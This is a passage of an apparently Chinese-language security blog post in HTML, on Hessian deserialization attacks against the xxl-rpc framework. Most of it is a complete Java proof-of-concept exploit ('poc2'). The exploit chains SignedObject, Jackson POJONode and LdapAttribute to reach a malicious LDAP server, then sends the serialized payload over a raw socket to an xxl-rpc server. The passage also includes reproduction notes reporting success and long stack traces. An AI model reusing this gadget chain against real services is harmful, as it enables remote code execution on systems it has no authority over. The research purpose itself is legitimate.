class="hljs-params">(Object o)</span> <span class="hljs-keyword">throws</span> Exception &#123;<br>        <span class="hljs-type">AdvisedSupport</span> <span class="hljs-variable">advisedSupport</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">AdvisedSupport</span>();<br>        advisedSupport.setTarget(o);<br>        <span class="hljs-type">Constructor</span> <span class="hljs-variable">constructor</span> <span class="hljs-operator">=</span> Class.forName(<span class="hljs-string">&quot;org.springframework.aop.framework.JdkDynamicAopProxy&quot;</span>).getConstructor(AdvisedSupport.class);<br>        constructor.setAccessible(<span class="hljs-literal">true</span>);<br>        <span class="hljs-type">InvocationHandler</span> <span class="hljs-variable">handler</span> <span class="hljs-operator">=</span> (InvocationHandler) constructor.newInstance(advisedSupport);<br>        <span class="hljs-type">Object</span> <span class="hljs-variable">proxy</span> <span class="hljs-operator">=</span> Proxy.newProxyInstance(ClassLoader.getSystemClassLoader(), <span class="hljs-keyword">new</span> <span class="hljs-title class_">Class</span>[]&#123;Templates.class&#125;, handler);<br>        <span class="hljs-keyword">return</span> proxy;<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<h4 id="exp2"><a href="#exp2" class="headerlink" title="exp2"></a>exp2</h4><p>SignedObject-&gt;Jackson-&gt;LdapAttribute</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br><span class="line">95</span><br><span class="line">96</span><br><span class="line">97</span><br><span class="line">98</span><br><span class="line">99</span><br><span class="line">100</span><br><span class="line">101</span><br><span class="line">102</span><br><span class="line">103</span><br><span class="line">104</span><br><span class="line">105</span><br><span class="line">106</span><br><span class="line">107</span><br><span class="line">108</span><br><span class="line">109</span><br><span class="line">110</span><br><span class="line">111</span><br><span class="line">112</span><br><span class="line">113</span><br><span class="line">114</span><br><span class="line">115</span><br><span class="line">116</span><br><span class="line">117</span><br><span class="line">118</span><br><span class="line">119</span><br><span class="line">120</span><br><span class="line">121</span><br><span class="line">122</span><br><span class="line">123</span><br><span class="line">124</span><br><span class="line">125</span><br><span class="line">126</span><br><span class="line">127</span><br><span class="line">128</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">import</span> com.fasterxml.jackson.databind.node.POJONode;<br><span class="hljs-keyword">import</span> com.sun.org.apache.xpath.internal.objects.XString;<br><span class="hljs-keyword">import</span> com.xxl.rpc.core.serialize.impl.HessianSerializer;<br><span class="hljs-keyword">import</span> org.apache.ibatis.javassist.ClassPool;<br><span class="hljs-keyword">import</span> org.apache.ibatis.javassist.CtClass;<br><span class="hljs-keyword">import</span> org.apache.ibatis.javassist.CtMethod;<br><span class="hljs-keyword">import</span> org.springframework.aop.target.HotSwappableTargetSource;<br><span class="hljs-keyword">import</span> sun.reflect.ReflectionFactory;<br><br><span class="hljs-keyword">import</span> javax.management.BadAttributeValueExpException;<br><span class="hljs-keyword">import</span> javax.naming.CompositeName;<br><span class="hljs-keyword">import</span> java.io.OutputStream;<br><span class="hljs-keyword">import</span> java.lang.reflect.*;<br><span class="hljs-keyword">import</span> java.net.Socket;<br><span class="hljs-keyword">import</span> java.security.*;<br><span class="hljs-keyword">import</span> java.util.HashMap;<br><br><span class="hljs-keyword">public</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">poc2</span> &#123;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">void</span> <span class="hljs-title function_">main</span><span class="hljs-params">(String[] args)</span> <span class="hljs-keyword">throws</span> Exception &#123;<br>        <span class="hljs-keyword">try</span> &#123;<br>            <span class="hljs-type">ClassPool</span> <span class="hljs-variable">pool1</span> <span class="hljs-operator">=</span> ClassPool.getDefault();<br>            <span class="hljs-type">CtClass</span> <span class="hljs-variable">jsonNode</span> <span class="hljs-operator">=</span> pool1.get(<span class="hljs-string">&quot;com.fasterxml.jackson.databind.node.BaseJsonNode&quot;</span>);<br>            <span class="hljs-type">CtMethod</span> <span class="hljs-variable">writeReplace</span> <span class="hljs-operator">=</span> jsonNode.getDeclaredMethod(<span class="hljs-string">&quot;writeReplace&quot;</span>);<br>            jsonNode.removeMethod(writeReplace);<br>            jsonNode.toClass();<br><br>        &#125; <span class="hljs-keyword">catch</span> (Exception e) &#123;<br>        &#125;<br><br>        <span class="hljs-type">Class</span>&lt;?&gt; <span class="hljs-variable">aClass</span> <span class="hljs-operator">=</span> Class.forName(<span class="hljs-string">&quot;com.sun.jndi.ldap.LdapAttribute&quot;</span>);<br>        <span class="hljs-type">Constructor</span>&lt;?&gt; <span class="hljs-variable">declaredConstructor</span> <span class="hljs-operator">=</span> aClass.getDeclaredConstructors()[<span class="hljs-number">0</span>];<br>        declaredConstructor.setAccessible(<span class="hljs-literal">true</span>);<br>        <span class="hljs-type">Object</span> <span class="hljs-variable">obj</span> <span class="hljs-operator">=</span> declaredConstructor.newInstance(<span class="hljs-string">&quot;exp&quot;</span>);<br>        setFieldValue(obj, <span class="hljs-string">&quot;baseCtxURL&quot;</span>, <span class="hljs-string">&quot;ldap://127.0.0.1:8888&quot;</span>);<br>        setFieldValue(obj, <span class="hljs-string">&quot;rdn&quot;</span>, <span class="hljs-keyword">new</span> <span class="hljs-title class_">CompositeName</span>( <span class="hljs-string">&quot;a/x&quot;</span>));<br><br>        <span class="hljs-type">POJONode</span> <span class="hljs-variable">node2</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">POJONode</span>(obj);<br>        <span class="hljs-type">BadAttributeValueExpException</span> <span class="hljs-variable">val</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">BadAttributeValueExpException</span>(<span class="hljs-literal">null</span>);<br>        setFieldValue(val, <span class="hljs-string">&quot;val&quot;</span>, node2);<br><br>        <span class="hljs-type">KeyPairGenerator</span> <span class="hljs-variable">keyPairGenerator</span> <span class="hljs-operator">=</span> KeyPairGenerator.getInstance(<span class="hljs-string">&quot;RSA&quot;</span>);<br>        <span class="hljs-type">KeyPair</span> <span class="hljs-variable">keyPair</span> <span class="hljs-operator">=</span> keyPairGenerator.generateKeyPair();<br>        <span class="hljs-type">PrivateKey</span> <span class="hljs-variable">privateKey</span> <span class="hljs-operator">=</span> keyPair.getPrivate();<br>        <span class="hljs-type">Signature</span> <span class="hljs-variable">signature</span> <span class="hljs-operator">=</span> Signature.getInstance(<span class="hljs-string">&quot;MD2withRSA&quot;</span>);<br>        signature.initSign(privateKey);<br>        <span class="hljs-type">SignedObject</span> <span class="hljs-variable">signedObject</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">SignedObject</span>(val, privateKey,signature );<br><br>        <span class="hljs-type">POJONode</span> <span class="hljs-variable">node</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">POJONode</span>(signedObject);<br><br>        Object xstring;<br>        <span class="hljs-type">HotSwappableTargetSource</span> <span class="hljs-variable">hotSwappableTargetSource1</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HotSwappableTargetSource</span>(node);<br>        xstring = <span class="hljs-keyword">new</span> <span class="hljs-title class_">XString</span>(<span class="hljs-literal">null</span>);<br>        <span class="hljs-type">HotSwappableTargetSource</span> <span class="hljs-variable">hotSwappableTargetSource2</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HotSwappableTargetSource</span>(xstring);<br>        <span class="hljs-type">HashMap</span> <span class="hljs-variable">map</span> <span class="hljs-operator">=</span> map2equals(hotSwappableTargetSource1, hotSwappableTargetSource2);<br><br>        <span class="hljs-type">byte</span>[] exp;<br>        <span class="hljs-type">HessianSerializer</span> <span class="hljs-variable">serializer</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HessianSerializer</span>();<br>        exp = serializer.serialize(map);<br><br>        <span class="hljs-type">int</span> <span class="hljs-variable">length</span> <span class="hljs-operator">=</span> exp.length;<br>        <span class="hljs-type">byte</span>[] <span class="hljs-variable">newArray</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">byte</span>[length + <span class="hljs-number">4</span>];<br>        newArray[<span class="hljs-number">0</span>] = (<span class="hljs-type">byte</span>) ((length &gt;&gt; <span class="hljs-number">24</span>) &amp; <span class="hljs-number">0xFF</span>);<br>        newArray[<span class="hljs-number">1</span>] = (<span class="hljs-type">byte</span>) ((length &gt;&gt; <span class="hljs-number">16</span>) &amp; <span class="hljs-number">0xFF</span>);<br>        newArray[<span class="hljs-number">2</span>] = (<span class="hljs-type">byte</span>) ((length &gt;&gt; <span class="hljs-number">8</span>) &amp; <span class="hljs-number">0xFF</span>);<br>        newArray[<span class="hljs-number">3</span>] = (<span class="hljs-type">byte</span>) (length &amp; <span class="hljs-number">0xFF</span>);<br>        System.arraycopy(exp, <span class="hljs-number">0</span>, newArray, <span class="hljs-number">4</span>, length);<br>        <span class="hljs-type">Socket</span> <span class="hljs-variable">socket</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">Socket</span>(<span class="hljs-string">&quot;127.0.0.1&quot;</span>, <span class="hljs-number">7080</span>);<br>        <span class="hljs-type">OutputStream</span> <span class="hljs-variable">outputStream</span> <span class="hljs-operator">=</span> socket.getOutputStream();<br>        outputStream.write(newArray);<br>        outputStream.flush();<br>        outputStream.close();<br><br>    &#125;<br><br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">void</span> <span class="hljs-title function_">setFieldValue</span><span class="hljs-params">(<span class="hljs-keyword">final</span> Object obj, <span class="hljs-keyword">final</span> String fieldName, <span class="hljs-keyword">final</span> Object value)</span> <span class="hljs-keyword">throws</span> Exception &#123;<br>        <span class="hljs-keyword">final</span> <span class="hljs-type">Field</span> <span class="hljs-variable">field</span> <span class="hljs-operator">=</span> getField(obj.getClass(), fieldName);<br>        field.set(obj, value);<br>    &#125;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">HashMap</span>&lt;Object, Object&gt; <span class="hljs-title function_">map2equals</span><span class="hljs-params">(Object o, Object o2)</span> <span class="hljs-keyword">throws</span> Exception &#123;<br>        <span class="hljs-type">HashMap</span>&lt;Object, Object&gt; <span class="hljs-variable">s</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>&lt;&gt;();<br>        setFieldValue(s, <span class="hljs-string">&quot;size&quot;</span>, <span class="hljs-number">2</span>);<br>        Class&lt;?&gt; nodeD;<br>        <span class="hljs-keyword">try</span> &#123;<br>            nodeD = Class.forName(<span class="hljs-string">&quot;java.util.HashMap$Node&quot;</span>);<br>        &#125; <span class="hljs-keyword">catch</span> (ClassNotFoundException e) &#123;<br>            nodeD = Class.forName(<span class="hljs-string">&quot;java.util.HashMap$Entry&quot;</span>);<br>        &#125;<br>        <span class="hljs-type">Constructor</span>&lt;?&gt; <span class="hljs-variable">nodeDons</span> <span class="hljs-operator">=</span> nodeD.getDeclaredConstructor(<span class="hljs-type">int</span>.class, Object.class, Object.class, nodeD);<br>        nodeDons.setAccessible(<span class="hljs-literal">true</span>);<br>        <span class="hljs-type">Object</span> <span class="hljs-variable">tbl</span> <span class="hljs-operator">=</span> Array.newInstance(nodeD, <span class="hljs-number">2</span>);<br>        Array.set(tbl, <span class="hljs-number">0</span>, nodeDons.newInstance(<span class="hljs-number">0</span>, o, <span class="hljs-string">&quot;key1&quot;</span>, <span class="hljs-literal">null</span>));<br>        Array.set(tbl, <span class="hljs-number">1</span>, nodeDons.newInstance(<span class="hljs-number">0</span>, o2, <span class="hljs-string">&quot;key2&quot;</span>, <span class="hljs-literal">null</span>));<br>        setFieldValue(s, <span class="hljs-string">&quot;table&quot;</span>, tbl);<br>        <span class="hljs-keyword">return</span> s;<br>    &#125;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">Field</span> <span class="hljs-title function_">getField</span><span class="hljs-params">(<span class="hljs-keyword">final</span> Class&lt;?&gt; clazz, <span class="hljs-keyword">final</span> String fieldName)</span> &#123;<br>        <span class="hljs-type">Field</span> <span class="hljs-variable">field</span> <span class="hljs-operator">=</span> <span class="hljs-literal">null</span>;<br>        <span class="hljs-keyword">try</span> &#123;<br>            field = clazz.getDeclaredField(fieldName);<br>            field.setAccessible(<span class="hljs-literal">true</span>);<br>        &#125;<br>        <span class="hljs-keyword">catch</span> (NoSuchFieldException ex) &#123;<br>            <span class="hljs-keyword">if</span> (clazz.getSuperclass() != <span class="hljs-literal">null</span>)<br>                field = getField(clazz.getSuperclass(), fieldName);<br>        &#125;<br>        <span class="hljs-keyword">return</span> field;<br>    &#125;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> &lt;T&gt; <span class="hljs-type">T</span> <span class="hljs-title function_">createWithConstructor</span> <span class="hljs-params">( Class&lt;T&gt; classToInstantiate, Class&lt;? <span class="hljs-built_in">super</span> T&gt; constructorClass, Class&lt;?&gt;[] consArgTypes,</span><br><span class="hljs-params">                                                Object[] consArgs )</span> <span class="hljs-keyword">throws</span> NoSuchMethodException, InstantiationException, IllegalAccessException, InvocationTargetException &#123;<br>        <span class="hljs-comment">// 可以根据提供的Class的构造器来为classToInstantiate新建对象</span><br>        <span class="hljs-type">Constructor</span>&lt;? <span class="hljs-built_in">super</span> T&gt; <span class="hljs-variable">objCons</span> <span class="hljs-operator">=</span> constructorClass.getDeclaredConstructor(consArgTypes);<br>        objCons.setAccessible(<span class="hljs-literal">true</span>);<br>        <span class="hljs-comment">// 实现不调用原有构造器去实例化一个对象，相当于动态增加了一个构造器</span><br>        <span class="hljs-type">Constructor</span>&lt;?&gt; <span class="hljs-variable">sc</span> <span class="hljs-operator">=</span> ReflectionFactory.getReflectionFactory()<br>                .newConstructorForSerialization(classToInstantiate, objCons);<br>        sc.setAccessible(<span class="hljs-literal">true</span>);<br>        <span class="hljs-keyword">return</span> (T) sc.newInstance(consArgs);<br>    &#125;<br><br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">createWithoutConstructor</span><span class="hljs-params">(String classname)</span> <span class="hljs-keyword">throws</span> ClassNotFoundException, InvocationTargetException, NoSuchMethodException, InstantiationException, IllegalAccessException &#123;<br>        <span class="hljs-keyword">return</span> createWithoutConstructor(Class.forName(classname));<br>    &#125;<br><br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> &lt;T&gt; <span class="hljs-type">T</span> <span class="hljs-title function_">createWithoutConstructor</span> <span class="hljs-params">( Class&lt;T&gt; classToInstantiate )</span><br>            <span class="hljs-keyword">throws</span> NoSuchMethodException, InstantiationException, IllegalAccessException, InvocationTargetException &#123;<br>        <span class="hljs-keyword">return</span> createWithConstructor(classToInstantiate, Object.class, <span class="hljs-keyword">new</span> <span class="hljs-title class_">Class</span>[<span class="hljs-number">0</span>], <span class="hljs-keyword">new</span> <span class="hljs-title class_">Object</span>[<span class="hljs-number">0</span>]);<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<h3 id="0x03-复现"><a href="#0x03-复现" class="headerlink" title="0x03 复现"></a>0x03 复现</h3><p>com.xxl.rpc.sample.server.XxlRpcServerApplication</p>
+<p>直接起一个server</p>
+<p>发送poc，成功</p>
+<figure class="highlight tex"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><code class="hljs tex">Caused by: com.xxl.rpc.core.util.XxlRpcException: com.caucho.hessian.io.HessianProtocolException: expected string at 0x43<br>	at com.xxl.rpc.core.serialize.impl.HessianSerializer.deserialize(HessianSerializer.java:56)<br>	at com.xxl.rpc.core.remoting.net.impl.netty.codec.NettyDecoder.decode(NettyDecoder.java:42)<br>	at io.netty.handler.codec.ByteToMessageDecoder.decodeRemovalReentryProtection(ByteToMessageDecoder.java:529)<br>	at io.netty.handler.codec.ByteToMessageDecoder.callDecode(ByteToMessageDecoder.java:468)<br>	... 21 common frames omitted<br>Caused by: com.caucho.hessian.io.HessianProtocolException: expected string at 0x43<br>	at com.caucho.hessian.io.Hessian2Input.error(Hessian2Input.java:2926)<br>	at com.caucho.hessian.io.Hessian2Input.expect(Hessian2Input.java:2874)<br>	at com.caucho.hessian.io.Hessian2Input.readString(Hessian2Input.java:1407)<br>	at com.caucho.hessian.io.Hessian2Input.readObjectDefinition(Hessian2Input.java:2163)<br>	at com.caucho.hessian.io.Hessian2Input.readObject(Hessian2Input.java:2105)<br>	at com.xxl.rpc.core.serialize.impl.HessianSerializer.deserialize(HessianSerializer.java:53)<br></code></pre></td></tr></table></figure>
+
+<p>poc2</p>
+<p>生成，然后起一个ldap服务，绑定恶意ser</p>
+<p>成功</p>
+<figure class="highlight tex"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br><span class="line">95</span><br><span class="line">96</span><br><span class="line">97</span><br><span class="line">98</span><br><span class="line">99</span><br><span class="line">100</span><br><span class="line">101</span><br><span class="line">102</span><br><span class="line">103</span><br><span class="line">104</span><br><span class="line">105</span><br><span class="line">106</span><br><span class="line">107</span><br><span class="line">108</span><br><span class="line">109</span><br><span class="line">110</span><br><span class="line">111</span><br><span class="line">112</span><br><span class="line">113</span><br><span class="line">114</span><br><span class="line">115</span><br><span class="line">116</span><br><span class="line">117</span><br><span class="line">118</span><br><span class="line">119</span><br><span class="line">120</span><br><span class="line">121</span><br><span class="line">122</span><br><span class="line">123</span><br><span class="line">124</span><br><span class="line">125</span><br><span class="line">126</span><br><span class="line">127</span><br><span class="line">128</span><br><span class="line">129</span><br><span class="line">130</span><br></pre></td><td class="code"><pre><code class="hljs tex">Caused by: java.lang.RuntimeException: com.fasterxml.jackson.databind.JsonMappingException: com.fasterxml.jackson.databind.JsonMappingException: com.fasterxml.jackson.databind.JsonMappingException: (was java.lang.NullPointerException) (through reference chain: com.sun.proxy.<span class="hljs-built_in">$</span>Proxy62[&quot;outputProperties&quot;]) (through reference chain: com.sun.jndi.ldap.LdapAttribute[&quot;attributeSyntaxDefinition&quot;]) (through reference chain: java.security.SignedObject[&quot;object&quot;])<br>	at com.fasterxml.jackson.databind.node.InternalNodeMapper.nodeToString(InternalNodeMapper.java:32)<br>	at com.fasterxml.jackson.databind.node.BaseJsonNode.toString(BaseJsonNode.java:136)<br>	at com.sun.org.apache.xpath.internal.objects.XString.equals(XString.java:392)<br>	at org.springframework.aop.target.HotSwappableTargetSource.equals(HotSwappableTargetSource.java:103)<br>	at java.util.HashMap.putVal(HashMap.java:634)<br>	at java.util.HashMap.put(HashMap.java:611)<br>	at com.caucho.hessian.io.MapDeserializer.readMap(MapDeserializer.java:114)<br>	at com.caucho.hessian.io.SerializerFactory.readMap(SerializerFactory.java:577)<br>	at com.caucho.hessian.io.Hessian2Input.readObject(Hessian2Input.java:2093)<br>	at com.xxl.rpc.core.serialize.impl.HessianSerializer.deserialize(HessianSerializer.java:53)<br>	at com.xxl.rpc.core.remoting.net.impl.netty.codec.NettyDecoder.decode(NettyDecoder.java:42)<br>	at io.netty.handler.codec.ByteToMessageDecoder.decodeRemovalReentryProtection(ByteToMessageDecoder.java:529)<br>	at io.netty.handler.codec.ByteToMessageDecoder.callDecode(ByteToMessageDecoder.java:468)<br>	... 21 common frames omitted<br>Caused by: com.fasterxml.jackson.databind.JsonMappingException: com.fasterxml.jackson.databind.JsonMappingException: com.fasterxml.jackson.databind.JsonMappingException: (was java.lang.NullPointerException) (through reference chain: com.sun.proxy.<span class="hljs-built_in">$</span>Proxy62[&quot;outputProperties&quot;]) (through reference chain: com.sun.jndi.ldap.LdapAttribute[&quot;attributeSyntaxDefinition&quot;]) (through reference chain: java.security.SignedObject[&quot;object&quot;])<br>	at com.fasterxml.jackson.databind.JsonMappingException.wrapWithPath(JsonMappingException.java:392)<br>	at com.fasterxml.jackson.databind.JsonMappingException.wrapWithPath(JsonMappingException.java:351)<br>	at com.fasterxml.jackson.databind.ser.std.StdSerializer.wrapAndThrow(StdSerializer.java:316)<br>	at com.fasterxml.jackson.databind.ser.std.BeanSerializerBase.serializeFields(BeanSerializerBase.java:782)<br>	at com.fasterxml.jackson.databind.ser.BeanSerializer.serialize(BeanSerializer.java:178)<br>	at com.fasterxml.jackson.databind.SerializerProvider.defaultSerializeValue(SerializerProvider.java:1142)<br>	at com.fasterxml.jackson.databind.node.POJONode.serialize(POJONode.java:115)<br>	at com.fasterxml.jackson.databind.ser.std.SerializableSerializer.serialize(SerializableSerializer.java:39)<br>	at com.fasterxml.jackson.databind.ser.std.SerializableSerializer.serialize(SerializableSerializer.java:20)<br>	at com.fasterxml.jackson.databind.ser.DefaultSerializerProvider.<span class="hljs-built_in">_</span>serialize(DefaultSerializerProvider.java:480)<br>	at com.fasterxml.jackson.databind.ser.DefaultSerializerProvider.serializeValue(DefaultSerializerProvider.java:319)<br>	at com.fasterxml.jackson.databind.ObjectWriter<span class="hljs-built_in">$</span>Prefetch.serialize(ObjectWriter.java:1518)<br>	at com.fasterxml.jackson.databind.ObjectWriter.<span class="hljs-built_in">_</span>writeValueAndClose(ObjectWriter.java:1219)<br>	at com.fasterxml.jackson.databind.ObjectWriter.writeValueAsString(ObjectWriter.java:1086)<br>	at com.fasterxml.jackson.databind.node.InternalNodeMapper.nodeToString(InternalNodeMapper.java:30)<br>	... 33 common frames omitted<br>Caused by: java.lang.RuntimeException: com.fasterxml.jackson.databind.JsonMappingException: com.fasterxml.jackson.databind.JsonMappingException: (was java.lang.NullPointerException) (through reference chain: com.sun.proxy.<span class="hljs-built_in">$</span>Proxy62[&quot;outputProperties&quot;]) (through reference chain: com.sun.jndi.ldap.LdapAttribute[&quot;attributeSyntaxDefinition&quot;])<br>	at com.fasterxml.jackson.databind.node.InternalNodeMapper.nodeToString(InternalNodeMapper.java:32)<br>	at com.fasterxml.jackson.databind.node.BaseJsonNode.toString(BaseJsonNode.java:136)<br>	at javax.management.BadAttributeValueExpException.readObject(BadAttributeValueExpException.java:86)<br>	at sun.reflect.GeneratedMethodAccessor17.invoke(Unknown Source)<br>	at sun.reflect.DelegatingMethodAccessorImpl.invoke(DelegatingMethodAccessorImpl.java:43)<br>	at java.lang.reflect.Method.invoke(Method.java:497)<br>	at java.io.ObjectStreamClass.invokeReadObject(ObjectStreamClass.java:1058)<br>	at java.io.ObjectInputStream.readSerialData(ObjectInputStream.java:1900)<br>	at java.io.ObjectInputStream.readOrdinaryObject(ObjectInputStream.java:1801)<br>	at java.io.ObjectInputStream.readObject0(ObjectInputStream.java:1351)<br>	at java.io.ObjectInputStream.readObject(ObjectInputStream.java:371)<br>	at java.security.SignedObject.getObject(SignedObject.java:180)<br>	at sun.reflect.GeneratedMethodAccessor20.invoke(Unknown Source)<br>	at sun.reflect.DelegatingMethodAccessorImpl.invoke(DelegatingMethodAccessorImpl.java:43)<br>	at java.lang.reflect.Method.invoke(Method.java:497)<br>	at com.fasterxml.jackson.databind.ser.BeanPropertyWriter.serializeAsField(BeanPropertyWriter.java:689)<br>	at com.fasterxml.jackson.databind.ser.std.BeanSerializerBase.serializeFields(BeanSerializerBase.java:774)<br>	... 44 common frames omitted<br>Caused by: com.fasterxml.jackson.databind.JsonMappingException: com.fasterxml.jackson.databind.JsonMappingException: (was java.lang.NullPointerException) (through reference chain: com.sun.proxy.<span class="hljs-built_in">$</span>Proxy62[&quot;outputProperties&quot;]) (through reference chain: com.sun.jndi.ldap.LdapAttribute[&quot;attributeSyntaxDefinition&quot;])<br>	at com.fasterxml.jackson.databind.JsonMappingException.wrapWithPath(JsonMappingException.java:392)<br>	at com.fasterxml.jackson.databind.JsonMappingException.wrapWithPath(JsonMappingException.java:351)<br>	at com.fasterxml.jackson.databind.ser.std.StdSerializer.wrapAndThrow(StdSerializer.java:316)<br>	at com.fasterxml.jackson.databind.ser.std.BeanSerializerBase.serializeFields(BeanSerializerBase.java:782)<br>	at com.fasterxml.jackson.databind.ser.BeanSerializer.serialize(BeanSerializer.java:178)<br>	at com.fasterxml.jackson.databind.SerializerProvider.defaultSerializeValue(SerializerProvider.java:1142)<br>	at com.fasterxml.jackson.databind.node.POJONode.serialize(POJONode.java:115)<br>	at com.fasterxml.jackson.databind.ser.std.SerializableSerializer.serialize(SerializableSerializer.java:39)<br>	at com.fasterxml.jackson.databind.ser.std.SerializableSerializer.serialize(SerializableSerializer.java:20)<br>	at com.fasterxml.jackson.databind.ser.DefaultSerializerProvider.<span class="hljs-built_in">_</span>serialize(DefaultSerializerProvider.java:480)<br>	at com.fasterxml.jackson.databind.ser.DefaultSerializerProvider.serializeValue(DefaultSerializerProvider.java:319)<br>	at com.fasterxml.jackson.databind.ObjectWriter<span class="hljs-built_in">$</span>Prefetch.serialize(ObjectWriter.java:1518)<br>	at com.fasterxml.jackson.databind.ObjectWriter.<span class="hljs-built_in">_</span>writeValueAndClose(ObjectWriter.java:1219)<br>	at com.fasterxml.jackson.databind.ObjectWriter.writeValueAsString(ObjectWriter.java:1086)<br>	at com.fasterxml.jackson.databind.node.InternalNodeMapper.nodeToString(InternalNodeMapper.java:30)<br>	... 60 common frames omitted<br>Caused by: java.lang.RuntimeException: com.fasterxml.jackson.databind.JsonMappingException: (was java.lang.NullPointerException) (through reference chain: com.sun.proxy.<span class="hljs-built_in">$</span>Proxy62[&quot;outputProperties&quot;])<br>	at 